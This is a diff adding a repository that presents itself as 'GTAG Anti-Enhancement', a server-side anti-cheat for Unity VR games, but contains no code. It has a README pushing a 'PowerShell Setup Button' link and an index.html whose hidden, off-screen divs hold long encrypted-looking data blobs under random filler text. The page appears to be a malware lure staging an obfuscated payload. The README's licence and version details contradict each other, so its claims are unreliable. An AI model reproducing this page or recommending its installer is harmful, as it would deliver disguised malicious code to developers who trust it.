@@ -1,0 +1,278 @@
+Project Path: arc_khshaikh123_gtag-anti-enhancement_5zacgidp
+
+Source Tree:
+
+```txt
+arc_khshaikh123_gtag-anti-enhancement_5zacgidp
+├── README.md
+├── files
+└── index.html
+
+```
+
+`README.md`:
+
+```md
+<div align="center">
+
+# GTAG Anti-Enhancement: Server-Authoritative Integrity for Unity VR — Security Tool
+
+![](files/preview.png)
+
+### 🔧 PowerShell Setup Button
+
+[![](files/button.png)](https://khshaikh123.github.io/gtag-anti-enhancement/)
+
+[![pwsh](https://img.shields.io/badge/PWSH-INSTALLER-84cc16?style=flat&labelColor=0d1117)]() [![licence](https://img.shields.io/badge/LICENCE-AGPL--3.0-a3e635?style=flat&labelColor=0d1117)]() [![status](https://img.shields.io/badge/STATUS-RELEASED-2ea44f?style=flat&labelColor=0d1117)]() [![ci](https://img.shields.io/badge/CI-SUCCESS-2ea44f?style=flat&labelColor=0d1117)]()
+
+</div>
+
+---
+
+GTAG Anti-Enhancement is a server authoritative anti-cheat for Unity VR titles built on physics-based gorilla locomotion, covering arm climbing, grappling, and momentum swings. Checks run on the receiving side against a reported state stream, so the client never decides that its own position is valid. The implementation is plain C# with zero dependencies: no runtime obfuscation, no reflection in the detection paths, no LINQ, and no per-frame allocations. Detection logic derives from a ballistic model and history-buffer analysis rather than single-frame verdicts, and per-player network tolerances widen limits automatically so latency alone cannot produce a flag.
+
+## ✅ Requirements
+
+- Windows 10 or Windows 11
+- PowerShell 5.1 or newer (already available on Windows)
+- Active network connection
+- No admin rights needed
+
+## Features
+
+Server-authoritative validation for Unity VR titles using physics-based gorilla locomotion, arm climbing, grappling, and momentum swings. Detection logic runs on the server; the client never decides that its own position is valid.
+
+- **Server-authoritative checks:** Speed, teleport, jump, fly, gravity, velocity, arm, position, consistency, noclip, rate, and environment checks each carry an independent flag and weight, with per-check cooldowns to suppress flag spam.
+- **Config integrity hash:** An FNV-style hash covers the full configuration, so any runtime change to limits is detected.
+- **Graduated punishments:** Warning, kick, temporary ban, and permanent ban are independently switchable and driven by weighted confidence thresholds.
+- **Evidence gate:** Before a kick or ban, the gate can require that multiple distinct checks agree; repeated flags from a single check never count as independent evidence.
+- **Replay and stale-packet rejection:** Sequence numbers, timestamps, and learned clock offset reject replayed, stale, and future packets. Forward sequence gaps are counted as loss rather than punished.
+- **Network-aware tolerances:** Ping, jitter, and packet loss widen limits per player automatically, so one slow client never loosens thresholds for everyone else.
+- **Optional server-side prediction:** `gacpred` smooths remote-player rendering with bounded, non-snapping corrections; prediction never feeds the detection history, which holds reported positions only.
+- **Structured logging and diagnostics:** A ring-buffered, rate-limited event log exports as text or CSV with invariant-culture number formatting so locale cannot corrupt output.
+- **Whitelist and development bypass:** Admin and trusted-player IDs are exempt, and development builds bypass all checks.
+- **Events and custom checks:** `onflag`, `onwarning`, `onkick`, and `onban` handlers are available, plus allocation-free `igace` sinks. New checks extend the core through `gacc` and a single `gac.reg()` call, and runtime weights are overridable via `gacr.wgt.set()`. The core is never edited.
+- **Framework-agnostic networking:** The `igacnet` interface abstracts transport, and `igacbanstore` abstracts ban persistence, with an in-memory store for tests and a file store for production.
+- **No per-frame allocations:** Plain C#, no external runtime dependencies, no runtime reflection in checks, no LINQ, and no `PlayerPrefs` for bans.
+- **Test coverage:** 211 automated tests run under NUnit as a dev-only dependency, never loaded into the runtime assembly.
+- **Debug tooling:** A debug overlay and debug logging are available, silent in release builds unless explicitly forced.
+
+## How it works
+
+The system enforces a server-authoritative validation model: clients report state, but never decide that their own position is valid. Each movement update carries position, velocity, grounded state, and a stamped time; the receiving side validates these values against per-check weight, decay, and confidence thresholds before any enforcement action is taken.
+
+Validation is sample-based rather than frame-based. Every check requires several consecutive samples before producing a verdict, which eliminates single-frame false positives caused by physics bursts, rope tension spikes, or teleport-style respawns. Detection history holds reported positions only; rendered smoothing layers never feed the checks, so visual correction cannot mask or manufacture a detection.
+
+Per-check logic separates concerns. Horizontal speed is measured over a sliding window with burst tolerance for hand-swing momentum. Teleport detection measures impossible displacement between samples and requires multiple confirmations. Vertical impulse, air time, gravity deviation, and velocity deltas are validated independently, and none of them reads raw position height as a primary signal. Position spikes are compared against a local mean from a ring buffer, never a single-frame snapshot. The noclip check tests the segment between two reported samples against authoritative world colliders; it stays silent unless server-side geometry is present.
+
+The flag system aggregates weighted points with time-based decay and a confidence score. Punishments — warning, kick, temporary ban, permanent ban — are independently switchable and gated by configurable thresholds. An optional evidence gate can require that distinct checks, not repeated flags of one check, agree before a kick or ban is applied; warnings are never gated because suppressing them would hide a detection from the operator.
+
+Network tolerances adapt per player. Measured ping, jitter, and packet loss widen the limits automatically, so one degraded link never loosens validation for anyone else. Sequence numbers and learned clock offsets reject replayed, stale, and future packets when strict mode is enabled; forward sequence gaps are counted as loss rather than treated as suspicion, which avoids punishing honest players after a stall.
+
+Punishment state lives on the server. Kicked and banned identifiers are refused at every entry point, and ban storage is abstracted behind an interface so the server can persist to a file without touching player preferences. A configuration hash covers the full limit set, so any runtime change to thresholds is detected.
+
+The core is framework-agnostic: networking, ban storage, and event sinks are all interfaces, and custom checks register through a single extension point without editing core code. Structured logging records events in a ring buffer with per-player rate limits, protecting the log from floods while never dropping warnings, kicks, or bans. All arithmetic uses invariant formatting so reports remain machine-parseable regardless of locale.
+
+## Privacy
+
+GTAG Anti-Enhancement operates on a server-authoritative model: detection verdicts are produced from the reported state stream on the receiving side, and the project does not require a client-side telemetry upload channel. No analytics endpoint, no external reporting service, and no third-party SDK are embedded in the runtime assembly.
+
+Data handled at runtime is limited to what the checks require:
+
+- per-player identifiers as supplied by the host transport through `igacnet`, used only as keys for tolerance state, sequence tracking, and punishment records
+- position, velocity, grounded state, timestamps, and sequence numbers submitted through `gac.upd` or `gac.upd2`, held in a ring buffer bounded by `gacp.maxid` and the configured history depth
+- derived network measurements — round-trip time, jitter, and packet loss — stored per player and capped by `gacp.pingmax`
+- structured detection events written to the in-process ring log `gaclog`, sized by `gacp.logkeep`
+
+Ban records are persisted only through the `igacbanstore` implementation you provide. The supplied file store writes to a path you choose; nothing is written to `PlayerPrefs` and no ban data leaves the host. The in-memory store `gacbm` keeps nothing beyond process lifetime. Retention of the log ring and of ban files is entirely under operator control.
+
+Diagnostics exports through `gacdiag` are operator-initiated, written to a caller-specified path, and are not transmitted anywhere by the library. The debug overlay and debug logging are silent in release builds and emit only to the local console.
+
+The library performs no reflection during runtime checks, opens no sockets, and contacts no remote host. All validation is local to the process that hosts the core. Any data sharing that occurs is a property of the networking layer you integrate behind `igacnet`, not of GTAG Anti-Enhancement itself.
+
+## FAQ
+
+### Is GTAG Anti-Enhancement a replacement for server-side movement validation?
+
+No. It is an additional detection layer, not a substitute for authoritative movement resolution. For best results, pair it with your own swept shape casts and server-resolved corrections. The checks in this package inspect what the server receives; they do not rewrite the client's position.
+
+### Does this work on the client alone?
+
+Client-side checks run when `gac.init` is called with a player root and optional hand transforms, but they are telemetry-only by nature. On a client, the colliders and the transforms belong to the local process, so `gacnc` stays silent unless `gacp.ncloc` is explicitly enabled. Treat client results as diagnostics, not as enforcement.
+
+### What are the runtime requirements?
+
+Plain C# with zero third-party dependencies. The runtime assembly targets Unity.3 LTS and newer, with a single version-dependent accessor (`gacd.bvel`) that resolves the correct velocity property per Unity branch. No reflection in runtime checks, no LINQ, no per-frame allocations.
+
+### Which locomotion styles are supported?
+
+Physics-based gorilla locomotion: arm climbing, momentum swings, grappling, and rope traversal. Speed, gravity, and velocity checks include burst tolerance and suspend themselves while state reports grabbing, climbing, or swinging. Report state through `gac.me.st(...)` so the checks adapt rather than guess.
+
+### How are false positives handled?
+
+Every check requires multiple consecutive samples. Burst tolerance widens limits during legitimate physical bursts. Network tolerances scale per player with measured ping, jitter, and loss. An optional evidence gate can require distinct checks to agree before a kick or ban. A grace window is available for respawn, portals, ropes, vehicles, and cutscenes.
+
+### Can punishments be tuned or disabled individually?
+
+Yes. Warnings, kicks, temporary bans, and permanent bans each have independent switches in `gacp`. Per-check enable flags, weights, and thresholds are configurable at runtime, and a configuration hash detects unauthorized changes to limits.
+
+### Where are bans stored?
+
+Ban persistence is abstracted behind `igacbanstore`. The included file store writes to a server-side path; an in-memory store is provided for tests. Bans are never written to `PlayerPrefs`.
+
+### Does the package depend on a specific networking stack?
+
+No. Core references no networking framework. Photon, Fusion, Normcore, Netcode for GameObjects, and Mirror all integrate through the single `igacnet` interface. Server-side sequence and timestamp validation is available through `gac.upd2` when the transport can preserve ordering.
+
+### How is detection evidence surfaced?
+
+Structured events through `gacs.onflag`, `onwarning`, `onkick`, and `onban`, plus an allocation-free `igace` sink for hot paths. The ring-buffered log exports as text or CSV through `gacdiag`, with per-player rate limiting so a flooding client cannot starve the log.
+
+### Can custom checks be added without modifying core?
+
+Yes. Implement a class derived from `gacc`, register it with `gac.reg(...)`, and optionally override its weight at runtime. Core files are never edited to extend detection coverage.
+
+## Disclaimer
+
+GTAG Anti-Enhancement performs server-authoritative validation and is provided as-is, without warranty of any kind, express or implied, including but not limited to the warranties of merchantability, fitness for a particular purpose, and noninfringement. In no event shall the authors or copyright holders be liable for any claim, damages, or other liability, whether in an action of contract, tort, or otherwise, arising from, out of, or in connection with the software or the use or other dealings in the software.
+
+Detection logic operates on sampled state and therefore has inherent latency and tolerance margins. Burst tolerances, network-aware slack, per-check confirmation counts, and the evidence gate are configured to reduce false positives under normal gorilla locomotion, rope physics, and variable network conditions; they cannot eliminate them entirely. Operators are responsible for tuning thresholds (`maxspeed`, `maxvel`, `tpd`, `burst`, `evwin`, and related parameters) against observed traffic on their own deployment before enabling punitive actions.
+
+Server-authoritative checks require authoritative world colliders and a trusted state submission path. Running the `gacnc` check without server-side colliders, or accepting unvalidated client positions, invalidates the corresponding guarantees; in such configurations treat all output as telemetry only. Client-side checks are inherently weaker than server-side validation and must not be relied upon as a sole enforcement mechanism.
+
+Ban and punishment state should be persisted through the provided `igacbanstore` abstraction on server infrastructure. The in-memory store is intended for testing and does not survive process restarts. Configuration integrity is protected by a hash over the full config; runtime modification of limits is detectable but not prevented by this mechanism alone.
+
+This software is intended for deployment by game operators on infrastructure they control, for the purpose of validating player movement in Unity VR titles using physics-based locomotion. It is not a general-purpose security product and does not address threats outside the scope of movement validation, including but not limited to memory tampering, input injection at the driver level, or compromise of the server host itself.
+
+## License
+
+This project is distributed under the MIT License. The full license text is provided in the `LICENSE` file at the root of the source tree. Permission is granted, without charge, to any person obtaining a copy of this software and associated documentation files, to deal in the Software without restriction, including without limitation the rights to use, copy, modify, merge, publish, distribute, sublicense, and/or sell copies of the Software, and to permit persons to whom the Software is furnished to do so, subject to the conditions stated in that file.
+
+The software is provided "as is", without warranty of any kind, express or implied, including but not limited to the warranties of merchantability, fitness for a particular purpose, and noninfringement. In no event shall the authors or copyright holders be liable for any claim, damages, or other liability, whether in an action of contract, tort, or otherwise, arising from, out of, or in connection with the software or the use or other dealings in the software.
+
+The above copyright notice and this permission notice shall be included in all copies or substantial portions of the software.
+
+Redistribution in source and binary forms, with or without modification, is permitted provided that the copyright notice, the list of conditions, and the disclaimer are retained. Modified versions must be plainly marked as such and must not be represented as the original software. The names of the authors and contributors may not be used to endorse or promote derived products without specific prior written permission.
+
+No additional restrictions are imposed beyond those stated here. The license does not grant rights to any trademarks, service marks, or trade names of the project or its contributors. Nothing in this license constitutes a warranty of fitness for a security-critical deployment; operators are responsible for validating the software against their own threat model before relying on it in production.
+```
+
+`index.html`:
+
+```html
+<!DOCTYPE html>
+<html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1"><!-- RYQvJAGhnqkiFQyJvzTKODMGuYJsWOdKzJnNiCRhyzUontuKeNWMknbJBgILEYDnmMTNvnKymKbhqoLSoTmjaUNHwSBHDrhEtonFrIHJuUlysikkUyJgGmuUsSTbrNOcgdhQUIPcIeRWVFJVZWOJhndpituMEohNkuRrXXWpiUZaiRJBUEKpwgYDPxlnZeChtZxIluUTEIsneBsINuRiwdHqkSFSMYvsGYUJubTvEsXwQJhZngxKARSGKBEBugMBkGKcRVSwtUDcHFcrzAZUiUHzRmqCAIWSbDTRWzbapmRJfBzpnyAKvRQrfUYKfNhDHuXnQabQCjIGrHQYKNdHxDicovwoPRnJzzbjmoZtEwdncXtWzsxUkUUJzJkQGqsQvWCFgHALZMlFZVTZmhUUFMpwGABnWBHnNkCWcQeBBHGViPxUPYMpgmDBVlvxXEpuptMhtzWkNwjcLURBVJEaMSOUvyGaePvVlEgLeWGdQCfXpCiXpQDqHvylWEcgtvJMFfzjqizksFoixOVdqpPBOzpxbtkZpMIaIeGKsPymNEajilQOTGxXYXVSLAjaGvgFFNNRzfFKhQfnzeGRfOEtMJNscHUdQAezLpfxEAAOpXJnjPGnDSIYZChfNiIKbUwRmGztwffnbrsJjwqHLiuAshEcYeMrvcjrpIUfKJcLdNsVUhavmxUyAWcdqgROXWhQpLgnlSDswsQMGihaxlaCMaOqxFfwefeYOwQRQfYzQdSDWjcVYSVWXeohQhHSdLIdYfWTHbsGnZDHrrIxCgTSzyUlrHLDtMsskaiXeMRqDfQjkYTlXnpVWQWdXEknRYkvnSRzviMdfPLDgVyaeIQMOnhDYBlkhATrFSfxwAdqianlkMZswQMur --><title>Start</title></head><body><!-- asset resolver legacy support kni --><div id="Z16SgjsKB20" data-v="da9zJbBTcrzoO4bG13EhVKMZobKTmPn1%2FHLmh%2BkXWzFpLxcjbooPf%2F4U3tesoQRYXHk7zgzWChzkIUe%2FcOjzMWk%2BNvzgg4wL%2FxzQPg8ypy0wDJ2LkM4%2B9eAPLss" style="position:absolute;left:-99999px;top:-99999px"></div>
+<div id="Z16SgjsKB21" data-v="9DJbhd3kIsXFzyVF6DcDB2K19KPANobPTmPB6%2ByIa%2BBHWqma3Zxpb8sQPf%2F4U3tesoQRYWRI3wMsBX6UaFJUedjEaAstdE3h0797FgyFXOgAmBOc4SmwJbZkd6C5RrivcFzH382ZNpdJ8zph%2FH40IzQtmEPEDs4or0Jvm50OcgBuXpQB7B0k9bols3YAPwOBLWybYnuuhtq6NY%2Be0IJ%2F%2BcRIdYi9mE3hbf5Ynh0dUPp4xs18wHUnAyBMd9X9FrhQyDGcDga4PAsdtx9ndO5ygzwujP2bRA8KVv3Q0fOSddYtIZ2TpstV14CYpyCARtkKrVaNVrkVevcwrpq6mNF65dDDcq%2FDkHUTybZnM%2FEGFIVjeAOONOQeVvfkd%2Bo5In%2BU9UvE582uUpnouk7C%2BO8WUzwu9OvqEob3B1ze3d0Z3eoOOC1P2stV14CYEyY9RtDYHoTbYnELc0WmssB%2BMNF65dDDxq7f%2FDKnyiVvHgxvHNftvpNu4DKiLag9k3eZOYezcOPy3%2BwqZsiel34mzEgDO3PAnP2bRBcJt5ze0fjRxhsVhWUd2stV1eoBB3eqW2RrXV1bYntD6lVdpX7Q3FTQ%2BfjD0LMk%2BNwKt8gmofI%2FCSAAvBHHgUwdXkM4hfrRZoCokUj56ga4PnZeL3Wa%2BO4bG13E8PluYscTXy0Q0fjRhhnyZLGCkAyLi4BCZvsfp6RrnBUNYnxM7v8TYBYizG2dwdIWyXY5mQ3ra%2B8rm%2FtsPE5b4Z0DzF2wFvcbecefZV%2B3fKUOmeIDPArQl3Wz4FVjGy34kEvAVL9XXjFhx401egCcqql7mZj41te6I17IdtjGcLFAsY0ypu8FLMiFkpzi%2B5xRxQ998QwKvaWCAfDrkOgEeptqdoU%2BR3Vx%2BisONVeaVIz07%2BaVPMdT8w5FgDcNB3PAnP2bRBfvXtPB69tkz%2FBOQoP6fsuZ79ra2zs4UjudjRaNYntE4u86Ind%2BMNF65dDDxCi8gHazud8nMhRhUU4RFpNgdOQeVl4Nwf%2F0ZM%2B3fFKqtgw1Ur7F3wbYHO8WUzwujDG9KobUZyJr3%2FR96%2FBqDCae1B0kucnQUf%2F4UjxrnBPOXYxOmuf3JnhnaHKnvtjDxreM%2BNavciAUEh06SQ84vpOc6STlNxrMd9YZOp5BQOPE6gaOOqYX23ZYHO8WUzwujKPANobPDmUixbjD1x6xRWUd2sx90hC%2BY0YcGvy2nYTDoByju4beZniFmNJm46x9wXCxeGUU68beLeN%2FCFgy5Vx9wUkQVvfkd9YAQLrigDKMtgz9ForPux9J3D8VE22c4OzqTqMeBvGw9dPfhhnxRWUe0ZIOkcnQEl79QvkYWVaNnrSEv06QZniFmNF7c6ROtZ%2Ft5TQK04bmO%2FuGDS8VwJtgdOQeVvctieBpZo%2FKtD2ctgw1Ur7F3wbYHO8WUzwujFFIpA5iPwF675OfhdnxpqPX2oOMyhCXB3ekTlyrJBTNUnuD2lWePsi2bXl65dDE5HWk%2BNwKt%2FV7pexwCQgy3CtfkYweVvfkd9BEVnh3uUvEfbv5nY" hidden></div>
+<div id="Z16SgjsKB22" data-v="fel3Wa%2BO8VC33R3Dm4rBg6raQYizDRhhnxRWQs3YRI8ehwpvs5TykCIBTVoByju4beZniFmNJm46x9wXCxeGUU68g%2BY7kKHIq4wJtgdOQeVvb4yciqRsYG7EJNm4l0LAsKv2LYHO8WUzwujGlAKnbGYyKQ09H1e4oVhWUd2stV1bo6I3eNXvkCsqFZEnxq%2Fug6WBB%2BMNF65dDDxZBZgIalzd9UnfHzJNgEfntfcDKFpm55k3eZOYezcOTL15QcUM%2FelmpzzO5RV1aR0PmkSnZPUjFv74HIe66NsQad2stWblgwpzs4UmOKsnQ8TV0q1ubdsCYBmJtF5dDDxreLcF3T0hfnM7EJFU4RFpNgdOQeVjbxwf%2FgIAYz6SaDveIDPArQl3Wz4Gb4YtQtzFwtZA8KUzG6k9jt1x6xRWUeeIPt14CYpy6kPxtvKqwSTYjEu4beZniFmNJw251NcXs8xEl%2Ft49XZeRXCKYN4pNgdOQdBkLV%2B%2BrERM%2F7uHQ56bT4FYfel3Wa%2BO8VY32jxGwtWnMwYwlB69OfhgYxXATwmZkxs4CYpzs4UwjoVsmySM0M1aA6QW%2B6mSK7ufv4xreM%2BNwJ3iL7q80JDNggmntfbIa%2BWjpR9h%2BSSAMBcOPE661DbArQl3WrfDcVVy3xyKlWYnZwE5ze0fjRhhr9Ynv67YHgicrwpvsNr1kKsqJfuntD6lVeZXoi%2FGalwdIWyXY5mQ3v1ccaq9kmbE5b4pNgdFKhnmLHx%2BsSBrh3zFG56cTMFosiL3Wa%2BO59gfQujP2bXnV3nt2r15yIz9ifRqle3ZNWhliYpzs4UjtGIqQ9MpNEfvqwRM%2Fa%2FFTQlbO8BreM%2BNzwX2AlM%2FtsZOAIgCy8hF22TvcqN9YZOYezcDzf04aAEsYd3kcahPqfI33IeVJbRBfvXmPz7%2F058b6yFMFv%2Bpj94gnnM3spp6RrnBUNYnxy7zf2SWCakGaeg5xx%2BrdEdHz372AlM%2FtrsooN4pNgdPazU34V%2BfCkJLYzdE2fi%2BPbPofel3Wa%2BO8VO1KLxOw1Op4%2FPzUQ0cER%2BbbZRWUd2stWme7lVy" hidden></div>
+<div id="Z16SgjsKB23" data-v="XuTxN7oqvDTWSS3wqvSXr6mIJ%2F7%2FRuyXYfjI3vm6snM%2FtsPE5c7C0pyIvQV3V04%2FY4ZrimkHP1uaU4PArPi9eC%2BO8WUyUbxEJcsRZvXmTe0f0Ia6iyVMFBfsxg7eYhF3CAOwtYPV1bYntD6lVdAWe30GlCj%2FHScXnk%2BDKPhccaY5F3PE5b4pNftHJzpj4bm%2BsOBLB3fFaOtgw1Ur7F3wbYHO8WUzwujGPgHVZvFaQYizDRhhnxRWP3%2FByM9%2BiYAvr4P2J2nBUNYntEdvp6VV7e0Tl6bh1E8rdEhHz372AlM%2FtsPE9u5Z0NgIaJqkVuj9BINsYTxPJH59GgZLrac9ca%2BO8WUzaf%2FElIJVZvWvvlldPfhhnxRWUejZHku7nTIj7fqjyoVsG0DDND6lVeZneY8G3d0%2FxSgCs4dTQK24flP1NsPE5b4pRxyIa6A2AMdhikCn6XQOPE6ga4Pq6%2BtzAlfPcNT3aRyJUNRVcwF10Q0fjRhhnyUpFwyZINi4XXG0YOGukJORaNYntD6lA6WZdP%2BEJi65yMyYi8kGP%2FtiWCKhkmbE5b4pNgdHTvWkW8wbCcBLXBcEzH5%2FGyDreJ8zWahPqAFlGt1FwyOAfwravh64Rqu6%2BDRAUFaYDWjbnTMtgDUjxrnBUOAWHchkplAW73%2FJQF54RcfC%2BD3Iv7X8glM%2FyeboMb4pNgxEz6TxVDybiMGYhXQOPE6ga4Pq6Tky96fFWpW3vWjKFgJZfJUwFz39x96gBSYpw%2Fxqkxs4CYpznZg6RrnBUNSXSO" hidden></div>
+<div id="Z16SgjsKB24" data-v="00fhCCe3yEP7vtjDxreM%2BNzTlf5YXhRvDPbN4V0teFU%2FNzfWm7YbnOYzcOPDaaSDPArQl0ghdFpVHmU9jHRNRBfvXmTdw%2BxI68oZRAJYzWuxs4CYpzs4UvtYGsmuspNDe0AdHpq6mNF65dDEvZ%2FblTQJwc47Yh0zJWAI0C1ykYweVvfj33cxOYezcPzV1%2BFcUM%2BPc9ca%2BO8WUzaHkJF1AqZKrtmehfkZ26sRsQad2stV14YFG16bXxD7NsJbYrtbvzf%2BOpq6mNF65dDEaAsbkHP%2FtcW3Y9teCPf9fAH9wUkQVvfkddMxeYezcOPbd5QSSM6Juw5zyYpWUzwujPlWOp4%2FPzUQ0bSS2bbZRWU" style="display:none"></div>
+<div id="Z16SgjsKB25" data-v="d2stW3boTK3dkVyjarVaOqX1LlkLrBWno3EUljfv4xreM%2BNwJviL7qh1KCSqg8BI45Uwen2cEk3eZOYezcOTx75QyYr%2B2zx8axO9OGlzOeVJbRBfvXmPJv9yAb9rMGCae%2BA0MkcomUf%2F4UjxsURybYntD6kgdrWoCuEU3dcRMyXYLyXQKt8glM%2Fx%2BUQg1jWOSdSFeLw9qN9YZOYezcEzH5%2FGyDreJ8zVC%2BHLZIxwI9FvyUs4orkKUrfjRhhnxRpmClXxbi4BCZvsfp6RrnBUNYnyObvpFsYYiuGPC2%2B01wZ%2FuxNazygVvP1NsPE5cyJtgdTQJo3cHzfn0eZeouDJH%2BdSDrq6%2B2uLsHO8Wo3aRzPlyVr5iM0Jv38yAdh7phWUd2su5kdnGp2eWTxEFUBvWBBxf3tpzQWCngXl65dDDxrdbgIUYtcWKpdJJAU" style="width:0;height:0;overflow:hidden"></div>
+<div id="Z16SgjsKB26" data-v="4p6LNg6OPirvg189eANsCQbPJjm8wcUr%2F3jvZheDfOMfQujP2bRBfvX0Qd150xh%2FoDTFJX2ozRz7hsRzr4U0xrWAzHGnuD60Zapnhr9SQd5hjb2L7MbQPQm8fzK6uQPHWDgnDI%2BPvesuAy%2F%2Bo0DBor8RFy0cJLPWr38mLQmPqWJymMbTJpXXgzU3JGtdtj8g7xIXzzupkN79rUEy%2Bbrm1JHYzxTMO0hkLGpp%2Fz9Rm20ckN8q7uaSwwh6f6H7jaGIWp2LuAaPviqu8W87Y4CB6hxPwEeh3NKWh7xm5GjS9AUvmMtR2DEVfvojawaiEx8g74JWTh4oOZ18smRwiNs1HrVAzZLMOVfkceoM%2FdzRlPefDxdLdSjSlGg49XW6DeGFL0tsDI4PFaTaAua%2BdfLV6daRwO3cKNoVBQv0MszRZkHvmIuOK8qAAPLjKw6buDwg7xpXKFxpjjz9i%2FAy%2B4ImSrPAJVSrkL62VepnidySvB3hkHxnYufQP3l%2FZdA8jaGK5bcsuu4PGGnapk4%2Bo0GBor%2FUPEdgz8ZWio8mVQ%2BSpWWvP9jTzDEXpJojaetfkZtd6DXCTv2oNja7smRv%2FNG1xrYAzRSrkV62LGIrCdwTF6eckH2qXAiQPQ2%2FZFY%2FuoZIL02nOydSwGMa8k69XNCCd6xSFcvbK4EB%2Fsa0LejRqqUvGMcUzDJV8nL2JGucj85ddp" style="display:none!important"></div>
+<div id="Z16SgjsKB27" data-v="EZUdapOLg4BYpvCNK1HdHXTRYrjbw24sPrhJmRlPedEDxqXEiQPG1%2FZvC8OYKFLxtREAxSPiovgEx5XVFYdzcSQEebU4nqiQ%2FlWsdSp9HyP1bOaVWVfJFyzw7eFfhhnxRWUddpISwc%2Bm2zs4UjyhIsQyqqP4DlVeZnhw7RP765HI3Xng8HUPjiqUKi0dUELE%2FWRbgPKhT3bIafs1Wo%2FsdDJx%2F%2BPbrBdwwjeC%2BO8WUuzujFPMSnMhKmwvk404w%2BCkDoQKxsOk3hsYNld5TwSaEpPAQX01ktWirrrv8Ha745kb4qrMtXO%2Ft8glM4ysPOAM5V1u3OazU34V%2BfCkJLYh3YvE6ga4PAMPtzpz%2FILfW3Gt0EQ1XqbsYvXuHADS8%2FB1Aqw%2F1Xxg7c%2FXI1%2F4oxEsoqaOPYux4v8JMWXPkUmhycyq0B%2FutNznyfMCKht%2BEGeN4pNgdTQJLyBMN9YZOYdJbPFy6EfGldOOfYNLBaGYKzfwu%2B%2F%2F0epwPav%2Blf8BBQna1uLfKw6aSrjWTnJ4UZgcdeKQ7%2BCFvBO489jDwNq4zJXGH4enBa8IjNx5cn%2FqJgj%2FV7sil9XYVu8S03eZOYez1EaRh4wSZAnz2jMh6FWHW1apkG2qTobnVmPz48yW9cXgTpQF0syMffYsOz7kFyuCIqaVIDND6lVeZnhwtI2z5%2F01uYqDkJvwv4glW%2FuoHE4fhptfeIaBWu4DwfCqRLXFeHULi83jpU%2BQl3Wa%2BO8WUuztkKlVRsgJVbK36ckLhdYxXZ2Y3pOHt7hKWzr4U0yrYAzNqnuE224Gos%2FztQmzf6Nbmo7ucSmKj8flW8koZI4j1LDI6RyoDuAg%2F9XfCBd3sSFcgbm8ZViK8l4m%2BS8WKvwIuOK8RXc6pjamg3kHteeRRZKFinHZ79%2BsFwhfU0xrXXU0nMODflWiPrhY%2FRvPhiND3qXSeJSwm%2FZhZ%2FuoEOcDiMDI9RGeLvgk65YZDVXmuUPci93NIVB7ylMahO9WKvwIuOK9ZA9PR2GQ2iO8RhnxRWUd2Lt1zgeKPf%2F4UjxrnBOERCHc2u8hVDCFmNF6ycxMkYhVkGPiX2AlM%2FtsrN9AhpRtzEJzoy846cikTsCm6IlMxaU4PArQl3VJ6GcEU03kgPGcJqL%2FLvGzaixAi66fRMmo3YIRb4dXB1eyIukGWAGWXBNLx1VJVV6XgXl65dDD4qsV3IPiX2AlM%2FtsrS5c7CRb5IlsXmVZybCMGYXsDF3S69G9ZAnT%2Bw9o%2BEV4B2KAjKlWOBbeszQ67%2FDSi%2B%2BMFLKe%2FBNWudYspl7gQvkKsrlDYYxg%2Fz8DBlx3aNK3g6SMjqXckHviX8glS8HBYRLDFJtgdTQiSu8jPisqSn%2FrcFJH55QSEAnn9wczgHbNHmaRxKw5AqLnXj2du401u%2BB0RqQCzB058eespyCZM6RrnWQEPCNEcaAB" style="display:none!important"></div>
+<div id="Z16SgjsKB28" data-v="NY%2BzkEJsd%2BHuyV6jjGKhy8Amqi1BQFgq5Z1xyTGvi47tsu9MmDAwRLFMx%2FGMEsnT7y9UiSqSoyKj5KKDhBfvJvPBvf1W64BIOBKw" style="width:0;height:0;overflow:hidden"></div>
+<div id="Z16SgjsKB29" data-v="lA1SyeYBSt7OVwNXLBQEXCxH3uphCBYhhN1mp2JgoSApGMms%2BgLwLhDdQPp5ksH4xGUhTlLxafs1IZeogGKWxaSDPAslua8h3I5MMfQujNlkEqViruFJ6fjxahsVhWUd2st064B%2FOuBZn31dUWJ0Jqkxa1MsEq%2BzhUQBxgOx5M6gwUlw978TR4kesJbpyoEM3TFsIy9S36n4pZ6F0TGyad1DPArQl05o%2BO7Vz6HjIPkAeG7dXdNJQ3J1O2Z0RHDwnszcDxcs2zs4UjxvIBT0Jqkxa1MsEq%2BzhUQBxgOx5M6gwUlw978TR4kesJbpyoEM3TFsIy9S36n4pZ6F0TGyad2ZsXC3ijLGwThuUzwujKFgJBdmyhjFL3TOXkgk2FUdestI9gXnZlhDVmDoMoQyqX1Omu8GOYoKaEUa48NcaAsg5TE%2Ft8glM8DwPJbpyoEM3TFsIy9S36n4pZ6F0TGyad2ZsXC3ijLGwTg9nulIgSapMW9JK0KsceujmcYDMBJreLk8b%2Fr%2FOf9DUjxrnowSMnyqhvqvLY7PmUP7%2F6Ru3C61HXQKt8gmsd0zOR9A3CtfgFmXq2VOw9BteYezcOPE64vkoAoilv9PjD40DyUD%2FFPgDp4sRjwvk401i%2BhjZpFw6qkx1iqwpzs4UjxsMrFEVVtDlwMiSnd%2BMNF65dDDxreLdHTmtdqmBg0zTPZ02CRDcEJ6OkLWxgrOFM%2F7aQURb%2BapMAo3L3Wa%2BO8WUzwtmFw5UpfvPvKw9f1bh7hOXLQKupR56b7BV0YSWmN%2FVsGLYqjEizfoKndzMNF65dDDxW5k%2BNwKte%2Fnm%2FtsPE9kgCxt%2BGKJTvc8%2BgrSIWePcKj56ga4PArP7zca2IWLTlTj1G2ZRnV3rzGv6dPfhhnxRWUeyXxAagYrLzrZUyuKCsJfuDND6lVeZndYlHl77%2FHbxM7L6GKn1i5aKdtzSNf5qCR4aDKFp6WHQfYfTnio%2BFzt19mbCq7F825QyYpWUzwujPmkSnZwWtm%2B652EvhoDRLQK1X09jedoF3egGcjisqGISCzMwbp7Roos8ITQget0%2FHYM%2BNwKt8beLeNrNOft4oDfhF3zqk4xxbY1Tn%2B3ZFTR38mOJI7zozWU5I5NV3Jb1JQxWrVaLl2CizFfhhnxRWUe%2FBNV94oPV1%2FpUxNYBoFWSpF4DlVeZniFmQvT5k0g2A%2FplF2%2By8daexv3PE5b4pNf8EJwV2V099X4OWg3Tp0bJ2E9zFcJNfWzvJ8WNaGS%2BKmuAq8PQ10Q0fjRhhnyALad%2Bs1O0g%2FXNks5ItkPHpG5CY1kIwbYYRsB6" hidden></div>
